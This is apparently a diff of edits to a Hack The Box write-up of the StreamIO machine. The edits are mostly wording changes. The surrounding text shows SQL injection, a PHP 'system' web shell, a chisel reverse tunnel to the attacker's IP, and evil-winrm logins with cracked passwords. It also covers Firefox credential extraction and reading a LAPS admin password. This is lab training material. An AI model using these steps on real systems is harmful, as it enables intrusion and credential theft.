@@ -12,7 +12,7 @@ description: "StreamIO involves subdomain enumeration, SQL injection, credential
 ## 📋 Initial Info
 - **Hostname:** `streamIO.htb`
 
-StreamIO is a medium-difficulty Windows machine that showcases how a series of seemingly small weaknesses can be chained together into a full domain compromise. The attack begins with subdomain enumeration, which uncovers a hidden application vulnerable to SQL injection. Exploiting this flaw allows us to extract user credentials from the backend database, crack them offline, and gain access to the site's administration portal.
+StreamIO is a medium difficulty Windows machine that showcases how a series of seemingly small weaknesses can be chained together into a full domain compromise. The attack begins with subdomain enumeration, which uncovers a hidden application vulnerable to SQL injection. Exploiting this flaw allows us to extract user credentials from the backend database, crack them offline, and gain access to the site's administration portal.
 
 Once inside the admin panel, I discover a Local File Inclusion (LFI) vulnerability that exposes the application's source code. Digging through the code reveals an additional file inclusion flaw that can be abused to achieve remote code execution and obtain an initial foothold on the target system.
 
@@ -20,7 +20,7 @@ After landing a shell, the focus shifts to internal enumeration. Using SQLCMD, I
 
 With these new credentials in hand, BloodHound highlights an interesting privilege path within Active Directory. Although direct access to a privileged account is unavailable, the compromised user has the ability to modify their own group memberships. By abusing this permission through PowerShell, I add myself to the Core Staff group and gain access to sensitive LDAP data. This ultimately leads to the disclosure of the administrator's LAPS password, providing full control of the target environment.
 
-StreamIO is an excellent example of how enumeration, credential hunting, Active Directory misconfigurations, and application-layer vulnerabilities can be combined to turn a low-privileged foothold into complete system compromise.
+StreamIO is an excellent example of how enumeration, credential hunting, Active Directory misconfigurations, and application layer vulnerabilities are combined to turn a low privileged foothold into complete system compromise.
 
 
 ---
@@ -103,7 +103,7 @@ OS and Service detection performed. Please report any incorrect results at https
 
 ### 🌐 Web Enumeration
 
-After spending some time poking around the Windows services, nothing immediately jumped out as a straightforward attack path. Rather than forcing the issue, I shifted my attention to the web services running on ports **80** and **443**.
+After spending some time poking around the Windows services, nothing immediately jumped out as a straightforward attack path. Rather than forcing the issue, I shift my attention to the web services running on ports **80** and **443**.
 
 The initial Nmap scan had already given me a useful clue. The SSL certificate revealed two hostnames:
 
@@ -118,7 +118,7 @@ Using `dig`, I discovered another hostname:
 
 - `dc.streamio.htb`
 
-Since it pointed back to the target, I added that one as well. It's always worth checking DNS on Windows targets—you never know when it will casually hand you another breadcrumb.
+Since it pointed back to the target, I added that one as well. It's always worth checking DNS on Windows targets you never know when it will hand you another breadcrumb.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/StreamIO]
@@ -161,7 +161,7 @@ dc.streamio.htb.        3600    IN      AAAA    dead:beef::d90:68bd:df0d:887b
 
 Port 80 turned out to be fairly boring. Visiting both `streamio.htb` and `watch.streamio.htb` simply displayed default IIS content with nothing particularly exciting.
 
-To make sure there weren't any hidden directories lurking beneath the surface, I ran some directory brute-forcing with FFUF.
+To make sure there weren't any hidden directories lurking beneath the surface, I ran some directory bruteforcing with FFUF.
 
 The results were underwhelming:
 
@@ -224,7 +224,7 @@ aspnet_client           [Status: 301, Size: 163, Words: 9, Lines: 2, Duration: 6
 
 And that's about it.
 
-With nothing useful on port 80, I moved on to HTTPS.
+With nothing useful on port 80, I moved to HTTPS.
 
 #### 443
 
@@ -240,7 +240,7 @@ That's already a more interesting attack surface than a plain IIS landing page.
 
 **StreamIO.htb**
 
-The main site contained several pages and functionality that looked like a typical streaming platform.
+The main site contained several pages and functionality that look like a typical streaming platform.
 
 ![Site 1](/images/streamio/site1.png)
 
@@ -331,7 +331,7 @@ While browsing through the `about` section, I found what appeared to be staff na
 **watch.StreamIO.htb**
 
 
-The second virtual host was considerably more interesting.
+The second virtual host was substantially more interesting.
 
 ![Site 2](/images/streamio/site2.png)
 
@@ -539,15 +539,11 @@ At this point I have a large username list and multiple cracked passwords.
 
 #### Credential Spraying
 
-My first attempt involved password spraying against Windows services using NetExec.
-
-Unfortunately, that didn't produce any valid domain credentials.
+My first attempt involved password spraying against Windows services using NetExec. Unfortunately, that didn't produce any valid domain credentials.
 
 No problem.
 
-The target had web logins too.
-
-I fed my username and password lists into Hydra and pointed it at the login form.
+The target had web logins too. I fed my username and password lists into Hydra and pointed it at the login form.
 
 A few seconds later Hydra came back with a winner.
 
@@ -627,7 +623,7 @@ user                    [Status: 200, Size: 2444, Words: 208, Lines: 75, Duratio
 ```
 
 
-`debug` immediately stood out. Whenever I see a parameter named `debug`, my curiosity level instantly jumps from "interested" to "extremely interested."
+Whenever I see a parameter named `debug`, my curiosity level instantly jumps from "interested" to "extremely interested."
 
 Developers rarely create debug functionality with attackers in mind.
 
@@ -670,7 +666,7 @@ master                  [Status: 200, Size: 58, Words: 5, Lines: 2, Duration: 71
 ```
 
 
-`master.php` immediately looked suspicious.
+`master.php` looked suspicious.
 
 The filename sounded important, and important files tend to contain interesting code.
 
@@ -845,7 +841,7 @@ if(isset($_POST['include']))
 }
 ```
 
-Someone combined `file_get_contents()` and `eval()` on user-controlled input.
+Someone combined `file_get_contents()` and `eval()` on user controlled input.
 
 
 ## ⚡ Exploitation (Initial Access)
@@ -867,11 +863,11 @@ eval(file_get_contents($_POST['include']));
 
 If I can control the file being loaded, I control the code being executed.
 
-At that point this isn't merely an LFI but a Remote Code Execution vulnerability.
+At this point it isn't merely an LFI but a Remote Code Execution vulnerability.
 
 #### Building a Simple Payload
 
-To test the theory, I created a tiny PHP file on my attack machine and saved it as `lol.php.
+To test the theory, I created a tiny PHP file on my attack machine and saved it as `lol.php`.
 
 ```php
 system($_GET['cmd']);
@@ -925,10 +921,9 @@ On my listener, a connection immediately appeared.
 Now I have a shell!!
 
 
-
 ---
 
-
+I upgraded to a Meterpreter shell and upload winPEAS.exe (an enumeration script).
 
 ```shell
 (Meterpreter 1)(c:\ProgramData) > upload winPEAS.exe
@@ -943,10 +938,8 @@ Microsoft Windows [Version 10.0.17763.2928]
 (c) 2018 Microsoft Corporation. All rights reserved.
 ```
 
+I let this run in the background while I perform more manual enumeration.
 
-```shell
-evil-winrm -i dc.streamio.htb -u 'nikk37' -p 'get_dem_girls2@yahoo.com' 
-```
 
 ## 🛡️ Privilege Escalation
 
@@ -976,6 +969,8 @@ Mode              Size  Type  Last modified              Name
 100666/rw-rw-rw-  216   fil   2022-02-23 04:16:36 -0600  logout.php
 100666/rw-rw-rw-  4480  fil   2022-02-26 01:42:13 -0600  register.php
 ```
+
+I found some database credentials.
 
 ```php
 (Meterpreter 2)(c:\inetpub\streamio.htb) > cat login.php
@@ -1035,9 +1030,9 @@ Active Connections
   TCP    10.129.14.113:53       0.0.0.0:0              LISTENING       3000
 ```
 
-need to connect to mssql by performing port forwarding.
+I first need to connect to MSSQL by performing port forwarding since this is only exposed internally.
 
-my machine
+My Machine
 ```shell
 ┌─[split@parrot:~/Documents/HTB/StreamIO/www]
 └─❯ chisel server --reverse -p 8000                                           ──(Wed,Jun17)─┘
@@ -1048,7 +1043,7 @@ my machine
 ```
 
 
-on Target
+On Target
 ```shell
 c:\programdata>.\chisel.exe client 10.10.14.239:8000 R:1433:127.0.0.1:1433
 .\chisel.exe client 10.10.14.239:8000 R:1433:127.0.0.1:1433
@@ -1056,7 +1051,7 @@ c:\programdata>.\chisel.exe client 10.10.14.239:8000 R:1433:127.0.0.1:1433
 2026/06/17 20:52:59 client: Connected (Latency 62.9048ms)
 ```
 
-
+Connecting to the Database.
 ```shell
 ┌─[split@parrot:~/Documents/HTB/StreamIO/www]
 └─❯ mssqlclient.py db_admin@127.0.0.1 -p 1433                                 ──(Wed,Jun17)─┘
@@ -1134,7 +1129,7 @@ SQL (db_admin  db_admin@STREAMIO)>
 
 ```
 
-I already had this database.
+I already had this database so I'll check the next one.
 
 
 ```shell
@@ -1160,6 +1155,8 @@ id   username                                             password
 SQL (db_admin  db_admin@streamio_backup)>
 ```
 
+These are new so I'll see if I can crack the hashes.
+
 ```shell
 ┌─[split@parrot:~/Documents/HTB/StreamIO]
 └─❯ sudo john --wordlist=/usr/share/wordlists/rockyou.txt hashes2 --format=Raw-MD5                                                                                            ──(Wed,Jun17)─┘
@@ -1175,15 +1172,19 @@ Use the "--show --format=Raw-MD5" options to display all of the cracked password
 Session completed.
 ```
 
+Jackpot!
 `nikk37:get_dem_girls2@yahoo.com`
 
 From bloodhound data Nikk37 is part of the `Remote Management Users` group and has PSRemote Privileges.
 
 I can use evil-winrm or PSRemoting.
+```shell
+evil-winrm -i dc.streamio.htb -u 'nikk37' -p 'get_dem_girls2@yahoo.com' 
+```
 
-Now have user flag.
+Now I have the user flag.
 
-At this point I used SharpHound ingester to gather some data for bloodhound. I always like to look at the permissions of users that have directories on my computer.
+At this point I used SharpHound ingester to gather more data for bloodhound. I always like to look at the permissions of users that have directories on my computer.
 
 ```shell
 *Evil-WinRM* PS C:\Users\nikk37\desktop> net users
@@ -1213,7 +1214,7 @@ This user has the `WriteOwner` privilege over the group `Core Staff`.
 
 ### Lateral Movement (If Required)
 
-I'm sort of stuck for the moment and when that happens its time to do some password spraying. I have a lot of new passwords and credentials which I have added to my lists.
+I'm sort of stuck for the moment and when that happens its time to do some password spraying. I have a lot of new passwords and credentials which I have added to my list.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/StreamIO]
@@ -1227,7 +1228,7 @@ SMB         10.129.14.113   445    DC               [-] streamIO.htb\Lauren:high
 
 No luck, back the the drawing board.
 
-I ran winPEAS again and saw this.
+I looked at my winPEAS data again and saw this which I had missed.
 
 ```shell
 ÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍ¹ Browsers Information (T1217,T1539,T1555.003) ÌÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍÍ
@@ -1246,8 +1247,7 @@ I ran winPEAS again and saw this.
     [x] IO exception, places.sqlite file likely in use (i.e. Firefox is likely running).
 ```
 
-
-There's a tool used just fot this purpose but unfortunately it did not work for me. Not sure why since it seemed to work for other people.
+There is a Firefox credentials file! A tool exists just for this purpose but unfortunately it did not work for me. Not sure why since it seemed to work for other people.
 
 ```shell
 *Evil-WinRM* PS C:\programdata> .\LaZagne.exe browsers -v
@@ -1273,12 +1273,13 @@ There's a tool used just fot this purpose but unfortunately it did not work for 
 elapsed time = 0.0
 ```
 
+I'm going to have to do this a different way.
 
 So I need two files 
 - key4.db
 - logins.json
 
-I had to use this tool instead.
+I had to use this tool instead and it worked.
 
 ```shell
 (fire) ┌─[split@parrot:~/Tools/firepwd]
@@ -1358,7 +1359,7 @@ The command completed successfully.
 
 The **Core Staff** group has permission to read **LAPS** passwords.
 
-**Microsoft Local Administrator Password Solution (LAPS)** stores the local Administrator password for domain-joined machines in Active Directory. Only authorized users or groups can read those passwords. Since I've promoted myself into **Core Staff**, I can now retrieve the password for the Domain Controller's local Administrator account.
+**Microsoft Local Administrator Password Solution (LAPS)** stores the local Administrator password for domain joined machines in Active Directory. Only authorized users or groups can read those passwords. Since I've promoted myself into **Core Staff**, I can now retrieve the password for the Domain Controller's local Administrator account.
 
 I initially used **NetExec**.
 
@@ -1387,6 +1388,6 @@ Now that I have the local Administrator password for the Domain Controller, all 
 └─❯ evil-winrm -i streamio.htb -u 'administrator' -p 'XBx[4L{H4n0z58'  
 ```
 
-Overall, I learned a lot from this box although it was very challenging. It felt like I was hunting a needle in a haystack most of the time. Just to make it a bit more frustrating the creator decided to not put the flag the root flag in it's normal spot. It's located in Martin's Desktop folder.
+Overall, I learned a lot from this box although it was very challenging. It felt like I was hunting a needle in a haystack most of the time. Just to make it a bit more frustrating the creator decided to not put the root flag in it's normal spot. It's located in Martin's Desktop folder.
 
 The End
